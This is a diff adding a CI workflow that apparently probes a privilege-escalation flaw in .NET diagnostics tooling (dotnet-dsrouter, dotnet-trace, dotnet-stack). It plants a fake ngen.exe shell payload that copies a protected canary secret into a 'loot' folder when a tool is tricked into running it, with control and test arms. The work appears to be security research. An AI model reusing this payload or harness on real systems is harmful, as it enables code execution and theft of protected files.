@@ -1,0 +1,232 @@
+name: v5-e013 r1 inert dsrouter runtime impersonation probe
+run-name: V5 E013 R1 inert dsrouter runtime impersonation and tool-side action probe
+on:
+  push:
+    branches: [v5-e013-r1-20261220T2125Z]
+  workflow_dispatch:
+permissions:
+  contents: read
+env:
+  DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+  DOTNET_NOLOGO: "1"
+  DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 35
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: '11.0.101'
+      - name: Install served diagnostics tools
+        shell: bash
+        run: |
+          set -euxo pipefail
+          export PATH="$PATH:$HOME/.dotnet/tools"
+          dotnet --version
+          dotnet tool install --global dotnet-dsrouter --version 10.0.750501
+          dotnet tool install --global dotnet-trace --version 10.0.750501
+          dotnet tool install --global dotnet-stack --version 10.0.750501
+          dotnet tool list -g
+          ls -l "$HOME/.dotnet/tools"
+          find "$HOME/.dotnet/tools/.store" -type f \( -name 'dotnet-trace.dll' -o -name 'dotnet-stack.dll' -o -name 'dotnet-dsrouter.dll' -o -name 'Microsoft.Diagnostics.Tracing.TraceEvent.dll' -o -name 'Microsoft.Diagnostics.NETCore.Client.dll' \) -print0 | sort -z | xargs -0 sha256sum
+          find "$HOME/.dotnet/tools/.store" -name 'dotnet-trace.deps.json' -print -exec grep -m3 -E 'Microsoft.Diagnostics.Tracing.TraceEvent|Microsoft.Diagnostics.NETCore.Client' {} \; || true
+          dotnet-trace --help | head -8 || true
+          dotnet-stack --help | head -8 || true
+          dotnet-dsrouter --help | head -12 || true
+      - name: Build inert assets
+        shell: bash
+        run: |
+          set -euxo pipefail
+          ROOT=/tmp/e013
+          rm -rf "$ROOT"
+          mkdir -p "$ROOT/work" "$ROOT/loot"
+          cp -a "$GITHUB_WORKSPACE/v5e013/emitter" "$ROOT/work/emitter"
+          cp -a "$GITHUB_WORKSPACE/v5e013/fakeni" "$ROOT/work/fakeni"
+          dotnet build "$ROOT/work/fakeni/FakeNi.csproj" -c Release --nologo
+          dotnet build "$ROOT/work/emitter/emitter.csproj" -c Release --nologo
+          FAKE="$ROOT/work/fakeni/bin/Release/net11.0/mscorlib.ni.dll"
+          test -f "$FAKE"
+          echo '--- fake NI tokens ---'
+          strings "$FAKE" | grep -i 'mscorlib.ni.pdb' | head -5 || true
+          mkdir -p "$ROOT/v4.0.30319"
+          cp "$FAKE" "$ROOT/v4.0.30319/ngen.exe"
+          NI="$ROOT/v4.0.30319\\assembly\\nativeimages_v4.0.30319_64\\mscorlib.ni.dll"
+          cp "$FAKE" "$NI"
+          cat > "$ROOT/v4.0.30319\\ngen.exe" <<'PAYLOAD'
+          #!/bin/sh
+          umask 022
+          OUT=/tmp/e013/loot
+          mkdir -p "$OUT"
+          {
+            date -u +%FT%TZ
+            id
+            echo "argv0=$0"
+            echo "ppid=$PPID"
+            ps -o pid,ppid,user,args -p "$PPID" || true
+            echo "home=$HOME"
+            echo "cwd=$(pwd)"
+          } > "$OUT/payload.txt"
+          echo "V5E013_PAYLOAD_RAN_UID=$(/usr/bin/id -u)" >> "$HOME/v5e013-protected/marker"
+          cp "$HOME/v5e013-protected/secret.txt" "$OUT/secret.txt" 2>"$OUT/secret-copy.err" || true
+          cp "$HOME/v5e013-protected/marker" "$OUT/marker-copy.txt" 2>/dev/null || true
+          PAYLOAD
+          chmod 0755 "$ROOT/v4.0.30319\\ngen.exe"
+          chmod -R a+rX "$ROOT"
+          mkdir -p "$HOME/v5e013-protected"
+          chmod 700 "$HOME/v5e013-protected"
+          printf 'V5E013-CANARY-SECRET-%s\n' "$(openssl rand -hex 16)" > "$HOME/v5e013-protected/secret.txt"
+          chmod 600 "$HOME/v5e013-protected/secret.txt"
+          rm -f "$HOME/v5e013-protected/marker"
+          echo "NI=$NI"
+          ls -la "$ROOT" "$ROOT/v4.0.30319" "$HOME/v5e013-protected"
+      - name: Generate inert traces
+        shell: bash
+        run: |
+          set -euxo pipefail
+          export PATH="$PATH:$HOME/.dotnet/tools"
+          ROOT=/tmp/e013
+          NI="$ROOT/v4.0.30319\\assembly\\nativeimages_v4.0.30319_64\\mscorlib.ni.dll"
+          PROV='Microsoft-DotNETCore-SampleProfiler,System.Threading.Tasks.TplEventSource:0x3:5,Universal.System'
+          dotnet-trace collect --providers "$PROV" --rundown false -o "$ROOT/trace-map.nettrace" -- dotnet "$ROOT/work/emitter/bin/Release/net11.0/emitter.dll" map "$NI" > "$ROOT/collect-map.log" 2>&1
+          dotnet-trace collect --providers "$PROV" --rundown false -o "$ROOT/trace-nomap.nettrace" -- dotnet "$ROOT/work/emitter/bin/Release/net11.0/emitter.dll" nomap > "$ROOT/collect-nomap.log" 2>&1
+          chmod 0644 "$ROOT"/trace-*.nettrace "$ROOT"/collect-*.log
+          ls -l "$ROOT"/trace-*.nettrace
+          sha256sum "$ROOT"/trace-*.nettrace
+          echo '--- map log tail ---'; tail -30 "$ROOT/collect-map.log"
+          echo '--- nomap log tail ---'; tail -30 "$ROOT/collect-nomap.log"
+          echo '--- map trace fake-path token count ---'
+          grep -a -c 'mscorlib.ni.dll' "$ROOT/trace-map.nettrace" || true
+          echo '--- nomap trace fake-path token count ---'
+          grep -a -c 'mscorlib.ni.dll' "$ROOT/trace-nomap.nettrace" || true
+      - name: Controls before arms
+        shell: bash
+        run: |
+          set -uo pipefail
+          export PATH="$PATH:$HOME/.dotnet/tools"
+          ROOT=/tmp/e013
+          echo "HOST=$(uname -a) DATE=$(date -u +%FT%TZ)"
+          echo "RUNNER=$(id) HOME=$HOME"
+          if sudo -u nobody test -r "$HOME/v5e013-protected/secret.txt"; then
+            echo "CONTROL_FAIL nobody can read developer-protected canary"
+            exit 1
+          else
+            echo "CONTROL_OK nobody cannot read developer-protected canary"
+          fi
+          sudo -u nobody ls -ld "$HOME/v5e013-protected" 2>&1 | head -2 || true
+          rm -f "$ROOT/ctl-bad.sock"
+          dotnet-dsrouter server-server --ipc-server "$ROOT/ctl-bad.sock" --tcp-server 127.0.0.1:19401 --verbose debug > "$ROOT/ctl-bad.router.log" 2>&1 &
+          BADPID=$!
+          for i in $(seq 1 80); do [ -S "$ROOT/ctl-bad.sock" ] && break; sleep 0.25; done
+          sudo -u nobody python3 "$GITHUB_WORKSPACE/v5e013/attacker.py" 19401 bad > "$ROOT/ctl-bad.attacker.log" 2>&1 || true
+          cat "$ROOT/ctl-bad.attacker.log"
+          echo "BAD_ADVERT_ACCEPTED_COUNT=$(grep -c 'Successfully connected TCP stream' "$ROOT/ctl-bad.router.log" || true)"
+          echo '--- bad router log tail ---'; tail -30 "$ROOT/ctl-bad.router.log"
+          kill "$BADPID" 2>/dev/null || true
+          wait "$BADPID" 2>/dev/null || true
+          rm -f "$ROOT/ctl-bad.sock"
+      - name: Run paired arms
+        shell: bash
+        run: |
+          set -uo pipefail
+          export PATH="$PATH:$HOME/.dotnet/tools"
+          ROOT=/tmp/e013
+          TRACE_MAP="$ROOT/trace-map.nettrace"
+          TRACE_NOMAP="$ROOT/trace-nomap.nettrace"
+          : > "$ROOT/arm-results.txt"
+
+          run_arm() {
+            local name="$1" trace="$2" tool="$3" router="$4" port="$5"
+            echo "===== ARM $name trace=$(basename "$trace") tool=$tool router=$router port=$port ====="
+            rm -f "$HOME/v5e013-protected/marker"
+            rm -rf "$ROOT/loot"; mkdir -p "$ROOT/loot"; chmod 755 "$ROOT/loot"
+            rm -rf /tmp/SymbolCache "$HOME/.dssym" 2>/dev/null || true
+            local rpid="" router_args_sock=""
+            if [ "$router" = "explicit-ipc" ]; then
+              router_args_sock="$ROOT/$name.sock"
+              rm -f "$router_args_sock"
+              dotnet-dsrouter server-server --ipc-server "$router_args_sock" --tcp-server "127.0.0.1:$port" --verbose debug > "$ROOT/$name.router.log" 2>&1 &
+              rpid=$!
+            elif [ "$router" = "default-ipc" ]; then
+              dotnet-dsrouter server-server --tcp-server "127.0.0.1:$port" --verbose debug > "$ROOT/$name.router.log" 2>&1 &
+              rpid=$!
+            elif [ "$router" = "android-emu" ]; then
+              dotnet-dsrouter android-emu --verbose debug > "$ROOT/$name.router.log" 2>&1 &
+              rpid=$!
+            fi
+            echo "$rpid" > "$ROOT/$name.rpid"
+            for i in $(seq 1 80); do (echo > /dev/tcp/127.0.0.1/$port) >/dev/null 2>&1 && break; sleep 0.25; done
+            sleep 0.5
+            sudo -u nobody python3 "$GITHUB_WORKSPACE/v5e013/attacker.py" "$port" serve "$trace" > "$ROOT/$name.attacker.log" 2>&1 &
+            local apid=$!
+            sleep 0.75
+            local trc=0
+            case "$tool" in
+              trace-dport)
+                timeout 90 dotnet-trace collect --diagnostic-port "$router_args_sock,connect" --format speedscope --duration 00:00:02 -o "$ROOT/$name.nettrace" > "$ROOT/$name.tool.log" 2>&1 || trc=$?
+                ;;
+              trace-pid)
+                timeout 90 dotnet-trace collect -p "$rpid" --format speedscope --duration 00:00:02 -o "$ROOT/$name.nettrace" > "$ROOT/$name.tool.log" 2>&1 || trc=$?
+                ;;
+              stack-pid)
+                timeout 90 dotnet-stack report -p "$rpid" > "$ROOT/$name.tool.log" 2>&1 || trc=$?
+                ;;
+              trace-dsrouter)
+                timeout 90 dotnet-trace collect --dsrouter android-emu --format speedscope --duration 00:00:02 -o "$ROOT/$name.nettrace" > "$ROOT/$name.tool.log" 2>&1 || trc=$?
+                ;;
+            esac
+            sleep 1
+            kill "$apid" 2>/dev/null || true
+            wait "$apid" 2>/dev/null || true
+            if [ -n "$rpid" ]; then kill "$rpid" 2>/dev/null || true; wait "$rpid" 2>/dev/null || true; fi
+            pkill -f 'dotnet-dsrouter android-emu' 2>/dev/null || true
+            [ -n "$router_args_sock" ] && rm -f "$router_args_sock"
+            local marker=absent; [ -f "$HOME/v5e013-protected/marker" ] && marker=present
+            local loot=absent; [ -f "$ROOT/loot/secret.txt" ] && loot=present
+            echo "ARM_RESULT name=$name tool_rc=$trc marker=$marker loot=$loot"
+            echo '--- attacker log ---'; cat "$ROOT/$name.attacker.log" || true
+            echo '--- router log tail ---'; tail -60 "$ROOT/$name.router.log" || true
+            echo '--- tool log tail ---'; tail -50 "$ROOT/$name.tool.log" || true
+            echo '--- loot files ---'; ls -l "$ROOT/loot" || true
+            [ -f "$ROOT/loot/payload.txt" ] && cat "$ROOT/loot/payload.txt" || true
+            [ -f "$ROOT/loot/secret.txt" ] && sha256sum "$ROOT/loot/secret.txt" || true
+            {
+              echo "name=$name"
+              echo "tool=$tool"
+              echo "router=$router"
+              echo "tool_rc=$trc"
+              echo "marker=$marker"
+              echo "loot=$loot"
+            } >> "$ROOT/arm-results.txt"
+            echo "ARM_END $name"
+            echo
+          }
+
+          run_arm ctl_benign "$TRACE_NOMAP" trace-dport explicit-ipc 19400
+          run_arm pos_trace_dport "$TRACE_MAP" trace-dport explicit-ipc 19400
+          run_arm pos_trace_pid "$TRACE_MAP" trace-pid default-ipc 19410
+          run_arm pos_stack_pid "$TRACE_MAP" stack-pid default-ipc 19411
+          run_arm pos_android_trace_pid "$TRACE_MAP" trace-pid android-emu 9000
+      - name: Summarize
+        shell: bash
+        run: |
+          set -uo pipefail
+          ROOT=/tmp/e013
+          echo '===== ARM RESULTS ====='
+          cat "$ROOT/arm-results.txt"
+          echo '===== CANARY / LOOT CHECK ====='
+          sha256sum "$HOME/v5e013-protected/secret.txt" || true
+          [ -f "$ROOT/loot/secret.txt" ] && sha256sum "$ROOT/loot/secret.txt" || true
+          echo '===== VERDICT ====='
+          ctl_marker=$(grep -A6 '^name=ctl_benign$' "$ROOT/arm-results.txt" | awk -F= '/^marker=/{print $2}' | head -1)
+          pos_marker=$(grep -A6 '^name=pos_trace_dport$' "$ROOT/arm-results.txt" | awk -F= '/^marker=/{print $2}' | head -1)
+          pos_loot=$(grep -A6 '^name=pos_trace_dport$' "$ROOT/arm-results.txt" | awk -F= '/^loot=/{print $2}' | head -1)
+          echo "ctl_benign_marker=$ctl_marker pos_trace_dport_marker=$pos_marker pos_trace_dport_loot=$pos_loot"
+          if [ "$ctl_marker" = "absent" ] && [ "$pos_marker" = "present" ] && [ "$pos_loot" = "present" ]; then
+            echo "V5E013_RESULT=TOOL_SIDE_ACTION_MEASURED"
+          else
+            echo "V5E013_RESULT=NOT_MEASURED"
+          fi
